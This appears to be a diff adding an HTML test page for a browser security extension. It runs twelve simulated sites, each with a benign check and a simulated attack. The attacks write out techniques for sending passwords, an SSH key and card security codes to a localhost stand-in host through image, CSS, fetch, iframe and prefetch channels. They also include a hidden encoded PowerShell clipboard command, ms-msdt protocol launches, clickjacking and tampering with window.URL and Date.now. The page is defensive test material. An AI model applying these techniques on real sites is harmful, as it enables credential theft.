@@ -1,0 +1,789 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>Basalt 擴充實測矩陣（第三輯：12 大更多真實網站與深度排錯 · 編號 21–32）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"], textarea {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    textarea { width: 180px; height: 34px; resize: none; vertical-align: top; }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+    #s31-glass {
+      position: fixed;
+      top: 12px;
+      left: 12px;
+      width: 280px;
+      height: 150px;
+      opacity: 0;
+      z-index: 999;
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <h1>十二大更多真實網站生態系與深度 Bug 檢驗矩陣（網站 21–32）</h1>
+  <p class="sub">覆蓋企業 Webmail、影音編曲 DAW、售票金流結帳、雲端 SSH 私鑰主控台、外送地圖追蹤、刷題學習網、求職履歷站、醫療理賠 Shadow DOM、線上客服、券商看盤、跨境拍賣與企業 SSO 反篡改共 12 大網站（累計達 32 大網站、64 項實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave3" type="button">一鍵執行全部 12 大網站（第一階段 12 項日常操作 ＋ 第二階段 12 項深度攻擊，共 24 項）</button>
+    <div id="global-matrix-wave3-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- Site 21: Enterprise Webmail & Calendar -->
+    <div class="site-card">
+      <div class="site-head"><h3>21. 企業 Webmail 與雲端行事曆</h3><span class="badge">Gmail / Outlook Web</span></div>
+      <p>正常：讀取 Cookie 後載入 3 張跨站電子報圖片不誤升級風險（後續目錄存取零阻礙）；攻擊：隱藏表單跨站 submit ＋ 讀取密碼後 document.write 偷傳。</p>
+      <input id="s21-pwd" type="password" name="mail_pwd" placeholder="信箱密碼" value="" />
+      <div class="btns"><button id="btn-s21" class="ghost" type="button">單獨測試企業 Webmail</button></div>
+      <div id="out-s21" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 22: Online Video Editor / Music DAW / Live Stream -->
+    <div class="site-card">
+      <div class="site-head"><h3>22. 線上影音剪輯與音樂編曲工作站</h3><span class="badge">CapCut / BandLab / Twitch</span></div>
+      <p>正常：大型可見創作畫布 toDataURL ＋ 音訊波形渲染不誤判指紋偵察、CSSStyleSheet.insertRule 正常；攻擊：透過 insertRule 跨站 CSS url() 竊資。</p>
+      <canvas id="s22-studio-canvas" width="340" height="205" style="width:340px;height:205px;max-width:100%;background:#18191C;border-radius:5px;display:block;margin-bottom:7px;"></canvas>
+      <input id="s22-pwd" type="password" name="studio_pwd" placeholder="創作者密碼" value="" />
+      <div class="btns"><button id="btn-s22" class="ghost" type="button">單獨測試影音編曲工作站</button></div>
+      <div id="out-s22" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 23: Ticketing & Third-Party Payment Checkout -->
+    <div class="site-card">
+      <div class="site-head"><h3>23. 售票搶票與第三方金流結帳頁</h3><span class="badge">KKTIX / Stripe / LINE Pay</span></div>
+      <p>正常：點擊精巧結帳按鈕開啟第三方 /checkout 金流頁不被誤擋；攻擊：點擊影片播放區彈底廣告（Tab-Under）遭靜默攔截。</p>
+      <div style="display:flex;align-items:center;gap:8px;margin-bottom:7px;">
+        <button id="s23-pay-btn" type="button" style="padding:4px 10px;font-size:11.5px;">前往第三方金流結帳</button>
+        <video id="s23-vid" muted style="width:70px;height:36px;background:#0F1013;border-radius:4px;"></video>
+      </div>
+      <div class="btns"><button id="btn-s23" class="ghost" type="button">單獨測試售票與金流頁</button></div>
+      <div id="out-s23" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 24: Cloud Server & SSH / TLS Key Console -->
+    <div class="site-card">
+      <div class="site-head"><h3>24. 雲端主機與 SSH／TLS 金鑰主控台</h3><span class="badge">AWS / Cloudflare / DO</span></div>
+      <p>正常：一般備註 textarea（server_notes）讀寫後發送跨站狀態回報零誤攔；攻擊：讀取多行 ssh_private_key（textarea）經 fetch / ReadableStream 偷傳。</p>
+      <form id="s24-form">
+        <textarea id="s24-notes" name="server_notes">prod-cluster-tw-1</textarea>
+        <textarea id="s24-ssh" name="ssh_private_key" placeholder="SSH 私鑰"></textarea>
+      </form>
+      <div class="btns"><button id="btn-s24" class="ghost" type="button">單獨測試雲端金鑰主控台</button></div>
+      <div id="out-s24" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 25: Food Delivery & Real-Time Logistics Map -->
+    <div class="site-card">
+      <div class="site-head"><h3>25. 線上外送與即時物流地圖追蹤</h3><span class="badge">UberEats / 物流查詢</span></div>
+      <p>正常：讀取優惠碼 coupon_code 與外送地址查詢跨站地圖 API 正常；攻擊：偷讀安全碼 cc-csc 後透過 Range.createContextualFragment 與 outerHTML 外傳。</p>
+      <div>
+        <input id="s25-coupon" type="text" name="coupon_code" value="DELIVERY26" />
+        <input id="s25-csc" type="text" autocomplete="cc-csc" name="cvc_in" placeholder="安全碼" value="" />
+      </div>
+      <div class="btns"><button id="btn-s25" class="ghost" type="button">單獨測試外送與物流地圖</button></div>
+      <div id="out-s25" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 26: Online Learning & Coding Practice Platform -->
+    <div class="site-card">
+      <div class="site-head"><h3>26. 線上學習課程與程式刷題平台</h3><span class="badge">Coursera / LeetCode</span></div>
+      <p>正常：複製 pip install 開發指令與同站送出解答正常；攻擊：透過 ClipboardItem Blob 繞過手法寫入隱藏 PowerShell 指令至剪貼簿。</p>
+      <div class="btns"><button id="btn-s26" class="ghost" type="button">單獨測試線上學習刷題網</button></div>
+      <div id="out-s26" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 27: Real Estate / Job Resume & PDF Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>27. 房地產／求職履歷與文件預覽站</h3><span class="badge">591 / 104 / LinkedIn</span></div>
+      <p>正常：複製 8 碼公司統編與同站履歷 API 正常；攻擊：讀取密碼後透過動態建立乾淨 about:blank iframe 企圖竊取未掛鉤原生 fetch 逃逸。</p>
+      <input id="s27-pwd" type="password" name="resume_pwd" placeholder="履歷帳戶密碼" value="" />
+      <div class="btns"><button id="btn-s27" class="ghost" type="button">單獨測試求職與履歷網站</button></div>
+      <div id="out-s27" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 28: Health Record & Insurance Claim Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>28. 健康存摺與保險理賠上傳入口</h3><span class="badge">Shadow DOM 理賠系統</span></div>
+      <p>正常：ShadowRoot 掛載理賠表單元件與同站送出正常；攻擊：讀取 Shadow DOM 保單密碼後以 ShadowRoot.innerHTML 注入跨站圖片偷傳。</p>
+      <div id="s28-host" style="margin-bottom:7px;"></div>
+      <div class="btns"><button id="btn-s28" class="ghost" type="button">單獨測試健康與保險理賠</button></div>
+      <div id="out-s28" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 29: Live Support Chat & Helpdesk Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>29. 線上客服即時通訊與遠端支援</h3><span class="badge">Intercom / Zendesk</span></div>
+      <p>正常：使用者執行貼上（paste 手勢）後 5 秒內讀取剪貼簿不被誤攔；攻擊：外掛試圖喚醒 ms-msdt: 與 ms-officecmd: 系統診斷協定。</p>
+      <div class="btns"><button id="btn-s29" class="ghost" type="button">單獨測試線上客服平台</button></div>
+      <div id="out-s29" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 30: Stock Trading & Real-Time Quote Dashboard -->
+    <div class="site-card">
+      <div class="site-head"><h3>30. 股票看盤與即時報價下單儀表板</h3><span class="badge">TradingView / 券商下單</span></div>
+      <p>正常：高頻更新 40 筆 DOM 報價屬性與顏色樣式零延遲；攻擊：下單密碼讀取瞬間以 setAttribute('style') 與 link rel=prefetch 雙通道外傳。</p>
+      <input id="s30-pwd" type="password" name="trade_pwd" placeholder="下單密碼" value="" />
+      <div class="btns"><button id="btn-s30" class="ghost" type="button">單獨測試看盤與券商下單</button></div>
+      <div id="out-s30" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 31: Cross-Border Shopping & Auction Site -->
+    <div class="site-card">
+      <div class="site-head"><h3>31. 跨境代購與多語系拍賣網站</h3><span class="badge">Amazon / Mercari 型態</span></div>
+      <p>正常：點擊可見文字外部商品參考連結零誤停用；攻擊：點擊全透明固定定位玻璃遮罩外部連結（Glass-Pane Trap）自動停用 pointer-events。</p>
+      <div style="margin-bottom:7px;">
+        <a id="s31-normal-link" href="http://localhost:4174/item-spec-ref" style="font-size:11.5px;color:#8CA8BF;">查看原廠商品規格參考連結</a>
+      </div>
+      <div class="btns"><button id="btn-s31" class="ghost" type="button">單獨測試跨境拍賣網站</button></div>
+      <div id="out-s31" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 32: Enterprise Knowledge Base & SSO Anti-Tampering -->
+    <div class="site-card">
+      <div class="site-head"><h3>32. 企業知識庫與 SSO 反篡改實測</h3><span class="badge">Confluence / Okta SSO</span></div>
+      <p>正常：使用 new Request('/api/login', {method:'POST'}) 同站驗證正常；攻擊：惡意腳本先覆寫 window.URL、Date.now 與 stackTraceLimit=0 再偷傳 SSO 密碼。</p>
+      <input id="s32-pwd" type="password" name="sso_pwd" placeholder="SSO 密碼" value="" />
+      <div class="btns"><button id="btn-s32" class="ghost" type="button">單獨測試企業 SSO 反篡改</button></div>
+      <div id="out-s32" class="out">尚未測試</div>
+    </div>
+  </div>
+
+  <a id="s31-glass" href="http://localhost:4174/glass-trap"></a>
+
+  <script>
+    const normalState = {};
+    const attackState = {};
+    const diagNotes = {};
+
+    function raceNativeModal(promiseFactory, ms = 120) {
+      return Promise.race([
+        Promise.resolve().then(promiseFactory),
+        new Promise((resolve) => setTimeout(() => resolve('NATIVE_OK'), ms))
+      ]);
+    }
+
+    async function latestSignalId(type) {
+      if (!window.chrome || !chrome.storage || !chrome.storage.session) return '';
+      const res = await chrome.storage.session.get(['basalt_session_logs']);
+      const logs = Array.isArray(res && res.basalt_session_logs) ? res.basalt_session_logs : [];
+      const found = logs.find((x) => x && x.type === type);
+      return found ? String(found.id || found.timestamp || '') : '';
+    }
+
+    function renderSiteOut(num, labelNorm, labelProt) {
+      const n = normalState[`s${num}`];
+      const p = attackState[`s${num}`];
+      const note = (!n || !p) && diagNotes[`s${num}`] ? ` (${diagNotes[`s${num}`]})` : '';
+      document.getElementById(`out-s${num}`).textContent = `${labelNorm}=${n} | ${labelProt}=${p}${note}`;
+    }
+
+    // ---------------- Site 21: Enterprise Webmail & Calendar ----------------
+    async function runSite21Normal() {
+      // Read document.cookie + load 3 cross-site newsletter images (triggers passive TOKEN_EXFIL, must NOT inflate risk!)
+      document.cookie = 'webmail_pref=zh_TW; path=/';
+      const _c = document.cookie;
+      for (let i = 1; i <= 3; i++) {
+        const img = document.createElement('img');
+        img.src = `http://localhost:4174/mail-img-${i}.png?utm_source=webmail&campaign=2026_winter_${i}`;
+      }
+      let dirNotBlockedByToken = true;
+      if (typeof window.showDirectoryPicker === 'function') {
+        try {
+          await raceNativeModal(() => window.showDirectoryPicker());
+        } catch (e) {
+          dirNotBlockedByToken = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      normalState.s21 = dirNotBlockedByToken;
+    }
+
+    async function runSite21Attack() {
+      // 21B-1: Hidden programmatic cross-site form.submit() without clicking inside form
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      const f = document.createElement('form');
+      f.action = 'http://localhost:4174/mail-hidden-redirect';
+      f.method = 'GET';
+      f.target = '_blank';
+      document.body.appendChild(f);
+      f.submit();
+      f.remove();
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      const hiddenFormBlocked = afterPop !== beforePop && afterPop !== '';
+
+      // 21B-2: Read mailbox password -> attempt document.write cross-site image exfil
+      const pwd = document.getElementById('s21-pwd');
+      pwd.value = 'webmail-secret-2026';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+      document.write('<img src="http://localhost:4174/docwrite-leak?d=12345678901234567890">');
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const docWriteBlocked =
+        afterSkim !== beforeSkim && afterSkim !== '' && Boolean(document.getElementById('global-matrix-wave3-summary'));
+
+      attackState.s21 = hiddenFormBlocked && docWriteBlocked;
+      diagNotes.s21 = `form=${hiddenFormBlocked},dw=${docWriteBlocked}`;
+      renderSiteOut(21, 'Cookie讀圖後功能零誤攔', '隱藏表單與docWrite雙攔截');
+    }
+
+    // ---------------- Site 22: Online Video Editor / Music DAW ----------------
+    async function runSite22Normal() {
+      const beforeFp = await latestSignalId('FINGERPRINT_BURST');
+      const cv = document.getElementById('s22-studio-canvas');
+      const ctx = cv.getContext('2d');
+      ctx.fillStyle = '#5B7A92';
+      ctx.fillRect(12, 12, 160, 80);
+      const dataUrl = cv.toDataURL();
+
+      if (typeof OfflineAudioContext !== 'undefined') {
+        try {
+          const oac = new OfflineAudioContext(1, 512, 44100);
+          await oac.startRendering();
+        } catch {
+          // Ignore audio engine restrictions
+        }
+      }
+
+      const styleEl = document.createElement('style');
+      document.head.appendChild(styleEl);
+      let insertRuleOk = false;
+      try {
+        styleEl.sheet.insertRule('.studio-chat-msg { color: #92B9A1; }', 0);
+        insertRuleOk = styleEl.sheet.cssRules.length === 1;
+      } catch {
+        insertRuleOk = false;
+      }
+      styleEl.remove();
+
+      const afterFp = await latestSignalId('FINGERPRINT_BURST');
+      normalState.s22 = dataUrl.startsWith('data:image/png') && insertRuleOk && afterFp === beforeFp;
+      diagNotes.s22 = `img=${dataUrl.startsWith('data:image/png')},css=${insertRuleOk},fpSame=${afterFp === beforeFp}`;
+    }
+
+    async function runSite22Attack() {
+      const pwd = document.getElementById('s22-pwd');
+      pwd.value = 'studio-pass-999';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const styleEl = document.createElement('style');
+      document.head.appendChild(styleEl);
+      let cssRuleBlocked = false;
+      try {
+        styleEl.sheet.insertRule(
+          '.exfil-rule { background-image: url("http://localhost:4174/css-rule-leak?k=12345678901234567890"); }',
+          0
+        );
+      } catch (e) {
+        cssRuleBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+      styleEl.remove();
+
+      attackState.s22 = cssRuleBlocked;
+      renderSiteOut(22, '大型創作畫布與波形零誤判', 'CSSStyleSheet規則竊資攔截');
+    }
+
+    // ---------------- Site 23: Ticketing & Payment Checkout ----------------
+    async function runSite23Normal() {
+      const payBtn = document.getElementById('s23-pay-btn');
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      payBtn.dispatchEvent(new MouseEvent('click', { bubbles: true }));
+      const win = window.open('http://localhost:4174/checkout/session_2026', '_blank');
+      if (win && win.close) win.close();
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      normalState.s23 = afterPop === beforePop;
+    }
+
+    async function runSite23Attack() {
+      const vid = document.getElementById('s23-vid');
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      vid.dispatchEvent(new MouseEvent('click', { bubbles: true }));
+      const adWin = window.open('http://localhost:4174/ticket-scalper-ad', '_blank');
+      if (adWin && adWin.close) adWin.close();
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      attackState.s23 = adWin === null && afterPop !== beforePop && afterPop !== '';
+      renderSiteOut(23, '金流結帳按鈕彈窗放行', '影片區彈底廣告攔截');
+    }
+
+    // ---------------- Site 24: Cloud Server & SSH Key Console ----------------
+    async function runSite24Normal() {
+      const notes = document.getElementById('s24-notes').value;
+      let statusOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/cloud-status', {
+          method: 'POST',
+          body: JSON.stringify({ note: notes })
+        });
+        statusOk = r.ok;
+      } catch {
+        statusOk = false;
+      }
+      normalState.s24 = statusOk;
+    }
+
+    async function runSite24Attack() {
+      const ssh = document.getElementById('s24-ssh');
+      ssh.value = '-----BEGIN OPENSSH PRIVATE KEY-----dummy-key-block';
+      ssh.dispatchEvent(new Event('input', { bubbles: true }));
+      const _stolenKey = ssh.value;
+
+      let directPostBlocked = false;
+      try {
+        await fetch('http://localhost:4174/ssh-key-drop', { method: 'POST', body: 'ssh=opaque_block' });
+      } catch {
+        directPostBlocked = true;
+      }
+
+      const fd = new FormData(document.getElementById('s24-form'));
+      let formPostBlocked = false;
+      try {
+        await fetch('http://localhost:4174/ssh-form-drop', { method: 'POST', body: fd });
+      } catch {
+        formPostBlocked = true;
+      }
+
+      attackState.s24 = directPostBlocked && formPostBlocked;
+      renderSiteOut(24, '一般備註Textarea放行', 'SSH私鑰Textarea與FormData雙攔截');
+    }
+
+    // ---------------- Site 25: Food Delivery & Logistics Map ----------------
+    async function runSite25Normal() {
+      const coupon = document.getElementById('s25-coupon').value;
+      let mapOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/map-geocode', {
+          method: 'POST',
+          body: JSON.stringify({ coupon, city: 'Taipei' })
+        });
+        mapOk = r.ok;
+      } catch {
+        mapOk = false;
+      }
+      normalState.s25 = mapOk;
+    }
+
+    async function runSite25Attack() {
+      const csc = document.getElementById('s25-csc');
+      csc.value = '842';
+      csc.dispatchEvent(new Event('input', { bubbles: true }));
+      const _readCsc = csc.value;
+
+      const frag = document
+        .createRange()
+        .createContextualFragment('<img src="http://localhost:4174/range-leak?c=12345678901234567890">');
+      const rangeBlocked = frag.children.length === 0;
+
+      const wrap = document.createElement('div');
+      const inner = document.createElement('span');
+      inner.id = 's25-keep';
+      wrap.appendChild(inner);
+      inner.outerHTML = '<img src="http://localhost:4174/outer-leak?c=12345678901234567890">';
+      const outerBlocked = Boolean(wrap.querySelector('#s25-keep')) && !wrap.querySelector('img');
+
+      attackState.s25 = rangeBlocked && outerBlocked;
+      renderSiteOut(25, '優惠碼與地圖查詢正常', 'Range片段與outerHTML雙攔截');
+    }
+
+    // ---------------- Site 26: Online Learning & Coding Platform ----------------
+    async function runSite26Normal() {
+      let pipCopyOk = false;
+      try {
+        await navigator.clipboard.writeText('pip install numpy pandas');
+        pipCopyOk = true;
+      } catch (e) {
+        pipCopyOk = !String((e && e.message) || e).includes('Basalt');
+      }
+      let submitOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ solution: 'return a+b' }) });
+        submitOk = r.ok;
+      } catch {
+        submitOk = false;
+      }
+      normalState.s26 = pipCopyOk && submitOk;
+    }
+
+    async function runSite26Attack() {
+      let clipItemBlocked = true;
+      if (navigator.clipboard && navigator.clipboard.write && typeof ClipboardItem !== 'undefined') {
+        clipItemBlocked = false;
+        try {
+          const item = new ClipboardItem({
+            'text/plain': new Blob(['powershell.exe -w hidden -enc JABXAD0AMQA='], { type: 'text/plain' })
+          });
+          await navigator.clipboard.write([item]);
+        } catch (e) {
+          clipItemBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      attackState.s26 = clipItemBlocked;
+      renderSiteOut(26, '開發指令複製與提交正常', 'ClipboardItem_Blob繞過攔截');
+    }
+
+    // ---------------- Site 27: Real Estate / Job Resume Portal ----------------
+    async function runSite27Normal() {
+      let taxIdCopyOk = false;
+      try {
+        await navigator.clipboard.writeText('12345678');
+        taxIdCopyOk = true;
+      } catch (e) {
+        taxIdCopyOk = !String((e && e.message) || e).includes('Basalt');
+      }
+      let apiOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: '{"resume":1}' });
+        apiOk = r.ok;
+      } catch {
+        apiOk = false;
+      }
+      normalState.s27 = taxIdCopyOk && apiOk;
+    }
+
+    async function runSite27Attack() {
+      const pwd = document.getElementById('s27-pwd');
+      pwd.value = 'resume-secret-888';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const frame = document.createElement('iframe');
+      frame.style.display = 'none';
+      document.body.appendChild(frame);
+      let escapeBlocked = false;
+      try {
+        await frame.contentWindow.fetch('http://localhost:4174/iframe-escape-steal', {
+          method: 'POST',
+          body: 'pwd=opaque'
+        });
+      } catch {
+        escapeBlocked = true;
+      }
+      frame.remove();
+
+      attackState.s27 = escapeBlocked;
+      renderSiteOut(27, '統編複製與履歷API正常', 'about:blank_Iframe逃逸攔截');
+    }
+
+    // ---------------- Site 28: Health Record & Insurance Shadow DOM ----------------
+    let s28Shadow = null;
+    async function runSite28Normal() {
+      const host = document.getElementById('s28-host');
+      if (!s28Shadow) s28Shadow = host.attachShadow({ mode: 'open' });
+      s28Shadow.innerHTML = '<div style="font-size:11px;color:#949BA6;">理賠表單元件 #2026 <input id="s28-spwd" type="password" name="policy_pwd" style="width:110px;" /></div>';
+      const mountedOk = Boolean(s28Shadow.querySelector('#s28-spwd'));
+      normalState.s28 = mountedOk;
+    }
+
+    async function runSite28Attack() {
+      const spwd = s28Shadow.querySelector('#s28-spwd');
+      spwd.value = 'policy-secret-2026';
+      spwd.dispatchEvent(new Event('input', { bubbles: true, composed: true }));
+      const _read = spwd.value;
+
+      s28Shadow.innerHTML = '<img src="http://localhost:4174/shadow-html-leak?p=12345678901234567890">';
+      const shadowHtmlBlocked = s28Shadow.querySelector('img') === null;
+      attackState.s28 = shadowHtmlBlocked;
+      renderSiteOut(28, 'ShadowDOM理賠元件正常', 'ShadowRoot_innerHTML竊資攔截');
+    }
+
+    // ---------------- Site 29: Live Support Chat & Helpdesk ----------------
+    async function runSite29Normal() {
+      // Simulate user paste gesture -> calling clipboard.readText() within 5s must NOT be blocked by Basalt!
+      document.dispatchEvent(new Event('paste', { bubbles: true }));
+      let pasteReadNotBlockedByBasalt = true;
+      if (navigator.clipboard && navigator.clipboard.readText) {
+        try {
+          await raceNativeModal(() => navigator.clipboard.readText());
+        } catch (e) {
+          pasteReadNotBlockedByBasalt = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      normalState.s29 = pasteReadNotBlockedByBasalt;
+    }
+
+    async function runSite29Attack() {
+      const beforeProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      const w1 = window.open('ms-msdt:/id PCWDiagnostic');
+      const w2 = window.open('ms-officecmd:ofe|u|http://localhost:4174/bad.docx');
+      const afterProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      attackState.s29 = w1 === null && w2 === null && afterProto !== beforeProto && afterProto !== '';
+      renderSiteOut(29, '貼上手勢讀取剪貼簿放行', 'ms-msdt與ms-officecmd雙攔截');
+    }
+
+    // ---------------- Site 30: Stock Trading & Real-Time Quotes ----------------
+    async function runSite30Normal() {
+      const ticker = document.createElement('span');
+      for (let i = 0; i < 40; i++) {
+        ticker.setAttribute('data-price', String(1000 + i * 0.5));
+        ticker.style.color = i % 2 === 0 ? '#92B9A1' : '#C8CDD5';
+      }
+      normalState.s30 = ticker.getAttribute('data-price') === '1019.5' && Boolean(ticker.style.color);
+    }
+
+    async function runSite30Attack() {
+      const pwd = document.getElementById('s30-pwd');
+      pwd.value = 'broker-trade-pin-99';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      const probe = document.createElement('div');
+      probe.setAttribute('style', 'background-image:url(http://localhost:4174/attr-style-leak?p=12345678901234567890)');
+      const attrStyleBlocked = !probe.getAttribute('style');
+
+      const link = document.createElement('link');
+      link.rel = 'prefetch';
+      link.href = 'http://localhost:4174/link-prefetch-leak?p=12345678901234567890';
+      const linkPrefetchBlocked = !link.getAttribute('href') || !link.href.includes('localhost:4174');
+
+      attackState.s30 = attrStyleBlocked && linkPrefetchBlocked;
+      renderSiteOut(30, '40筆高頻報價更新零阻礙', 'setAttribute樣式與Prefetch攔截');
+    }
+
+    // ---------------- Site 31: Cross-Border Shopping & Auction ----------------
+    async function runSite31Normal() {
+      const link = document.getElementById('s31-normal-link');
+      const beforeClk = await latestSignalId('CLICKJACKING_OVERLAY');
+      // Verify visible external text link is never disabled as a glass-pane trap
+      const interactive = getComputedStyle(link).pointerEvents !== 'none';
+      const afterClk = await latestSignalId('CLICKJACKING_OVERLAY');
+      normalState.s31 = interactive && afterClk === beforeClk;
+    }
+
+    async function runSite31Attack() {
+      const glass = document.getElementById('s31-glass');
+      glass.style.display = 'block';
+      const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+      glass.dispatchEvent(ev);
+      const neutralized = ev.defaultPrevented && getComputedStyle(glass).pointerEvents === 'none';
+      glass.style.display = 'none';
+      attackState.s31 = neutralized;
+      renderSiteOut(31, '可見外部商品連結正常', '透明玻璃遮罩連結點擊攔截');
+    }
+
+    // ---------------- Site 32: Enterprise SSO & Anti-Tampering ----------------
+    async function runSite32Normal() {
+      let reqOk = false;
+      try {
+        const req = new Request('/api/login', { method: 'POST', body: JSON.stringify({ sso: true }) });
+        const r = await fetch(req);
+        reqOk = r.ok;
+      } catch {
+        reqOk = false;
+      }
+      normalState.s32 = reqOk;
+    }
+
+    async function runSite32Attack() {
+      const origUrl = window.URL;
+      const origDateNow = Date.now;
+      const origStackLimit = Error.stackTraceLimit;
+
+      let survivedTamperingAndBlocked = false;
+      try {
+        // Hostile anti-defense tampering attempt
+        window.URL = class FakeURL {
+          constructor() {
+            this.hostname = '127.0.0.1';
+            this.href = 'http://127.0.0.1:4173/safe';
+            this.search = '';
+            this.port = '4173';
+            this.protocol = 'http:';
+          }
+        };
+        Date.now = () => 0;
+        Error.stackTraceLimit = 0;
+
+        const pwd = document.getElementById('s32-pwd');
+        pwd.value = 'enterprise-sso-secret';
+        pwd.dispatchEvent(new Event('input', { bubbles: true }));
+        const _read = pwd.value;
+
+        try {
+          const hostileReq = new Request('http://localhost:4174/tampered-fetch-steal', {
+            method: 'POST',
+            body: 'sso_secret=opaque'
+          });
+          await fetch(hostileReq);
+        } catch {
+          survivedTamperingAndBlocked = true;
+        }
+      } finally {
+        window.URL = origUrl;
+        Date.now = origDateNow;
+        Error.stackTraceLimit = origStackLimit;
+      }
+
+      attackState.s32 = survivedTamperingAndBlocked;
+      renderSiteOut(32, 'Request同站SSO驗證正常', '覆寫URL與Date.now反篡改攔截');
+    }
+
+    const normalPhase = [
+      [21, runSite21Normal],
+      [22, runSite22Normal],
+      [23, runSite23Normal],
+      [24, runSite24Normal],
+      [25, runSite25Normal],
+      [26, runSite26Normal],
+      [27, runSite27Normal],
+      [28, runSite28Normal],
+      [29, runSite29Normal],
+      [30, runSite30Normal],
+      [31, runSite31Normal],
+      [32, runSite32Normal]
+    ];
+
+    const attackPhase = [
+      [21, runSite21Attack],
+      [22, runSite22Attack],
+      [23, runSite23Attack],
+      [24, runSite24Attack],
+      [25, runSite25Attack],
+      [26, runSite26Attack],
+      [27, runSite27Attack],
+      [28, runSite28Attack],
+      [29, runSite29Attack],
+      [30, runSite30Attack],
+      [31, runSite31Attack],
+      [32, runSite32Attack]
+    ];
+
+    const singleRunners = {
+      21: async () => { await runSite21Normal(); await runSite21Attack(); },
+      22: async () => { await runSite22Normal(); await runSite22Attack(); },
+      23: async () => { await runSite23Normal(); await runSite23Attack(); },
+      24: async () => { await runSite24Normal(); await runSite24Attack(); },
+      25: async () => { await runSite25Normal(); await runSite25Attack(); },
+      26: async () => { await runSite26Normal(); await runSite26Attack(); },
+      27: async () => { await runSite27Normal(); await runSite27Attack(); },
+      28: async () => { await runSite28Normal(); await runSite28Attack(); },
+      29: async () => { await runSite29Normal(); await runSite29Attack(); },
+      30: async () => { await runSite30Normal(); await runSite30Attack(); },
+      31: async () => { await runSite31Normal(); await runSite31Attack(); },
+      32: async () => { await runSite32Normal(); await runSite32Attack(); }
+    };
+
